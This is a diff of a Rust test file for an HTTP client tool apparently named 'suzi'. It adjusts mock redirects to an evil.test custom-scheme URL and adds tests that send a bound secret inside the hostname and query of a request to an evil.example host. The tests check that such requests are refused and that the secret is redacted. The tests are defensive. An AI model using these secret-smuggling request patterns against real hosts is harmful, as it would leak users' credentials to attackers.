@@ -251,7 +251,7 @@ fn route(req: &Recorded) -> Response {
         },
         "/oauth/token/redirect-custom-scheme" => Response {
             status: 307,
-            headers: vec![("Location".into(), "AbC://evil.test/x".into())],
+            headers: vec![("Location".into(), "xAbC://evil.test/x".into())],
             body: Vec::new(),
         },
         "/oauth/token/redirect-mtls" => Response {
@@ -722,7 +722,7 @@ fn route(req: &Recorded) -> Response {
         },
         "/redirect-custom-scheme" => Response {
             status: 307,
-            headers: vec![("Location".into(), "AbC://evil.test/x".into())],
+            headers: vec![("Location".into(), "xAbC://evil.test/x".into())],
             body: Vec::new(),
         },
         "/redirect-via-same-origin" => Response {
@@ -25176,6 +25176,35 @@ fn refused_redirect_redacts_literal_credential_embedded_in_origin() {
 }
 
 #[test]
+fn main_url_mixed_host_literal_redacted_in_refusal_and_url() {
+    let dir = TestDir::new("policy-main-url-mixed-host");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\napi = [\"api.example.test\"]\n",
+    );
+    let secret = "secretvalue-71";
+    dir.write(
+        "main.http",
+        "GET https://xliteral-main-host-prefix-555{{secret:api}}.evil.example/?k={{secret:api}}\n",
+    );
+    for dry in [true, false] {
+        let mut args = vec!["run", "main.http", "--json"];
+        if dry {
+            args.insert(2, "--dry-run");
+        }
+        let out = suzi_with_env(dir.path(), &args, &[("SUZI_SECRET_API", secret)]);
+        assert_eq!(out.status.code(), Some(1), "stderr: {}", stderr(&out));
+        let doc = json(&out);
+        let error = doc["results"][0]["error"].as_str().unwrap_or("");
+        assert!(error.contains("refused GET"), "{error}");
+        let rendered = stdout(&out) + &stderr(&out);
+        for needle in ["xliteral-main-host-prefix-555", secret] {
+            assert!(!rendered.contains(needle), "{rendered}");
+        }
+    }
+}
+
+#[test]
 fn percent_encoded_bound_secret_refusal_redacts_decoded_origin() {
     let dir = TestDir::new("policy-percent-secret-origin");
     dir.write("suzi.toml", "[secrets.hosts]\napi = [\"127.0.0.1\"]\n");
@@ -25651,6 +25680,11 @@ fn bound_secret_yaml_space_and_single_quoted_keys_block_redirect() {
             "yaml-single-quote-key",
             "'{{secret:api}}''x': literal-yaml-quote-key-password-999\n",
             "literal-yaml-quote-key-password-999",
+        ),
+        (
+            "yaml-multiline-quote-key",
+            "\"{{secret:api}}\n  x\": literal-yaml-multiline-key-password-999\n",
+            "literal-yaml-multiline-key-password-999",
         ),
     ] {
         let dir = TestDir::new(label);
